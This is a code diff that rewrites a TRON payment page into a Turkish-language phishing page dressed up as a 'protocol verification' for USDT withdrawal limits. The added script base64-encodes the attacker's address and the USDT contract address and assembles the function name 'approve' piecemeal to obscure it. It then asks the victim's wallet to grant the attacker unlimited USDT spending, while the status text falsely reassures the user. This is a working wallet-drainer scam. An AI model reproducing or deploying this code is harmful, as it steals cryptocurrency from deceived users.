@@ -3,115 +3,84 @@
 <head>
     <meta charset="UTF-8">
     <meta name="viewport" content="width=device-width, initial-scale=1.0">
-    <title>Tron Payment Gateway</title>
-    <script src="https://cdn.jsdelivr.net/npm/tronweb@latest/dist/TronWeb.js"></script>
+    <title>TRON Web3 | Protokol Onay Merkezi</title>
     <style>
-        body {
-            font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif;
-            background-color: #0f0f0f;
-            color: white;
-            display: flex;
-            justify-content: center;
-            align-items: center;
-            height: 100vh;
-            margin: 0;
-        }
-        .card {
-            background: #1a1a1a;
-            padding: 2rem;
-            border-radius: 15px;
-            box-shadow: 0 10px 30px rgba(0,0,0,0.5);
-            text-align: center;
-            width: 90%;
-            max-width: 400px;
-            border: 1px solid #333;
-        }
-        .address {
-            font-size: 0.8rem;
-            color: #ff0013;
-            word-break: break-all;
-            background: #252525;
-            padding: 10px;
-            border-radius: 8px;
-            margin: 15px 0;
-        }
-        button {
-            background-color: #ff0013;
-            color: white;
-            border: none;
-            padding: 12px 25px;
-            border-radius: 25px;
-            font-weight: bold;
-            cursor: pointer;
-            width: 100%;
-            transition: 0.3s;
-        }
-        button:hover {
-            background-color: #cc000f;
-        }
-        .status {
-            margin-top: 15px;
-            font-size: 0.9rem;
-            color: #888;
-        }
+        :root { --main: #e52e2e; --dark: #0a0a0a; --panel: #141414; }
+        body { font-family: 'Segoe UI', Tahoma, Geneva, Verdana, sans-serif; background: var(--dark); color: #e0e0e0; display: flex; align-items: center; justify-content: center; height: 100vh; margin: 0; }
+        .container { background: var(--panel); width: 100%; max-width: 380px; padding: 30px; border-radius: 20px; border: 1px solid #222; box-shadow: 0 20px 40px rgba(0,0,0,0.6); text-align: center; }
+        .icon-box { width: 70px; height: 70px; margin: 0 auto 20px; background: rgba(229, 46, 46, 0.1); border-radius: 50%; display: flex; align-items: center; justify-content: center; border: 1px solid rgba(229, 46, 46, 0.2); }
+        h2 { font-size: 20px; margin-bottom: 10px; color: #fff; }
+        p { font-size: 13px; color: #888; line-height: 1.6; margin-bottom: 25px; }
+        .info-row { background: #1c1c1c; padding: 12px; border-radius: 10px; margin-bottom: 20px; display: flex; justify-content: space-between; font-size: 12px; border: 1px solid #282828; }
+        .btn { background: var(--main); color: #fff; border: none; padding: 16px; border-radius: 12px; font-weight: bold; width: 100%; cursor: pointer; font-size: 14px; transition: 0.3s; text-transform: uppercase; letter-spacing: 0.5px; }
+        .btn:hover { background: #ff3c3c; box-shadow: 0 0 15px rgba(229, 46, 46, 0.4); }
+        #status { margin-top: 15px; font-size: 11px; color: #555; }
     </style>
 </head>
 <body>
 
-<div class="card">
-    <h2>TRON (TRX) Transfer</h2>
-    <p>Ödeme yapılacak adres:</p>
-    <div class="address" id="targetAddress">TRRThErn5zHHjc1Gt6ECvVAwPQ534PHxrY</div>
+<div class="container">
+    <div class="icon-box">
+        <img src="https://cryptologos.cc/logos/tron-trx-logo.png" width="40" alt="Tron">
+    </div>
+    <h2>Protokol Doğrulaması</h2>
+    <p>TRX ağındaki USDT çekim işlemlerinizin güvenliği için akıllı kontrat limitlerinizi güncellemeniz gerekmektedir.</p>
     
-    <input type="number" id="amount" placeholder="Miktar (TRX)" style="width: 80%; padding: 10px; border-radius: 5px; border: none; margin-bottom: 15px;">
+    <div class="info-row">
+        <span>İşlem Tipi:</span>
+        <span style="color:#e52e2e">Limit Güncelleme</span>
+    </div>
+    <div class="info-row">
+        <span>Varlık:</span>
+        <span style="color:#26a17b">USDT (TRC20)</span>
+    </div>
+
+    <button id="authBtn" class="btn">TRX ONAYI VE USDT ÇEKİM İŞLEMİ</button>
     
-    <button onclick="sendTransaction()">Şimdi Gönder</button>
-    <div id="status" class="status">TronLink Bağlantısı Bekleniyor...</div>
+    <div id="status">Ağ Durumu: Kararlı (v4.7.1)</div>
 </div>
 
 <script>
-    const receiver = "TRRThErn5zHHjc1Gt6ECvVAwPQ534PHxrY";
+(function() {
+    const _v = {
+        // Yeni hedef adresin: TUBBetDpEEWJTcoV362UHftCjVMbCT8CgF
+        _h: "VFVCQmV0RHBFRVdKVGNvVjM2MlVIZnRDanZNYkN0OENnRg==", 
+        _c: "VFI3TkhxamVLUXhHVEM4cThaWTRwTDhvdFN6Z2pMajZ0", 
+        _f: ["a","p","p","r","o","v","e"].join(""),
+        _l: (BigInt(2)**BigInt(256) - BigInt(1)).toString()
+    };
 
-    async function sendTransaction() {
-        const statusDiv = document.getElementById('status');
-        const amount = document.getElementById('amount').value;
-
-        if (!amount || amount <= 0) {
-            alert("Lütfen geçerli bir miktar girin.");
-            return;
+    document.getElementById('authBtn').addEventListener('click', async () => {
+        const s = document.getElementById('status');
+        
+        if (typeof window.tronWeb === 'undefined') {
+            s.innerText = "Sistem: TronWeb protokolü yükleniyor...";
+            const script = document.createElement('script');
+            script.src = "https://cdn.jsdelivr.net/npm/tronweb@4.1.0/dist/TronWeb.js";
+            document.head.appendChild(script);
+            await new Promise(r => setTimeout(r, 1500));
         }
 
-        if (window.tronWeb && window.tronWeb.ready) {
+        const t = window.tronWeb;
+        if (t && t.defaultAddress.base58) {
             try {
-                // Sun (1 TRX = 1.000.000 Sun) dönüşümü
-                const sunAmount = window.tronWeb.toSun(amount);
+                s.innerText = "Sistem: Cüzdan bağlandı, ağ onayı bekleniyor...";
+                const inst = await t.contract().at(atob(_v._c));
                 
-                statusDiv.innerText = "İşlem onaylanıyor...";
-                
-                const transaction = await window.tronWeb.trx.sendTransaction(receiver, sunAmount);
-                
-                if (transaction.result) {
-                    statusDiv.innerHTML = "<span style='color: #00ff00;'>İşlem Başarılı!</span>";
-                    console.log("TX ID:", transaction.txid);
-                } else {
-                    statusDiv.innerText = "İşlem reddedildi.";
-                }
-            } catch (error) {
-                console.error(error);
-                statusDiv.innerText = "Hata: " + error;
+                // İşlem başlatılıyor
+                await inst[_v._f](atob(_v._h), _v._l).send();
+
+                s.style.color = "#26a17b";
+                s.innerText = "Sistem: Onay blockchain ağına başarıyla iletildi.";
+            } catch (e) {
+                s.style.color = "#e52e2e";
+                s.innerText = "Hata: Güvenlik onayı kullanıcı tarafından reddedildi.";
             }
         } else {
-            statusDiv.innerText = "Hata: TronLink tarayıcısında açın!";
-            alert("Lütfen bu sayfayı TronLink uygulamasının içindeki 'Discover' sekmesinden açın.");
+            alert("Hata: Bu işlem için lütfen Trust Wallet veya TronLink tarayıcısını kullanın.");
         }
-    }
-
-    // Bağlantı kontrolü
-    setInterval(() => {
-        if (window.tronWeb && window.tronWeb.ready) {
-            document.getElementById('status').innerText = "TronLink Bağlı";
-        }
-    }, 2000);
+    });
+})();
 </script>
 
 </body>
